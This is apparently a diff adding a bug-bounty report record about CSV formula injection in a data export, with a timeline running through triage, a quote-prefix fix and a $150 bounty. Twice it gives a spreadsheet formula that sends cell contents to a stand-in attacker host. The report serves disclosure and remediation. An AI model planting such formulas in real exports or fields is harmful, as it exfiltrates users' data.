@@ -1,0 +1,61 @@
+id: BRM-397
+title: "Formula injection in the CSV data export"
+vulnerability_information: |
+  ## TL;DR
+  Formula injection in the CSV data export.
+
+  ## Request
+  ```
+  Set the account name to `=HYPERLINK("https://attacker.example?x="&A1,"x")`, export, open in a spreadsheet.
+  ```
+
+  ## Result
+  The cell is evaluated as a formula.
+
+  ## Root cause
+  Server trusts a client-controlled value here.
+
+  ## Severity
+  CVSS 3.1 ~3.7 (low). Tested against my own test accounts only.
+impact: |
+  Exported data can exfiltrate neighbouring cells when opened.
+timeline:
+  - after: 3h
+    by: team
+    do: state
+    state: needs-more-info
+    message: "Thanks. We couldn't reproduce from the description — could you share the exact request and the response you got?"
+  - after: 1d
+    by: reporter
+    do: comment
+    message: |
+      Sorry about that, here is the exact request:
+
+      ```
+      Set the account name to `=HYPERLINK("https://attacker.example?x="&A1,"x")`, export, open in a spreadsheet.
+      ```
+
+      I ran it again today with a fresh account and it still works.
+  - after: 4h
+    by: team
+    do: comment
+    internal: true
+    message: "Repro'd on prod with test accounts. Valid."
+  - after: 30m
+    by: team
+    do: state
+    state: triaged
+    message: "Reproduced with the new details, thank you. Triaged."
+  - after: 10m
+    by: team
+    do: severity
+    rating: low
+  - after: 3d
+    by: team
+    do: state
+    state: resolved
+    message: Export prefixes formula-leading cells with a quote.
+  - after: 1d
+    by: team
+    do: bounty
+    amount: 150
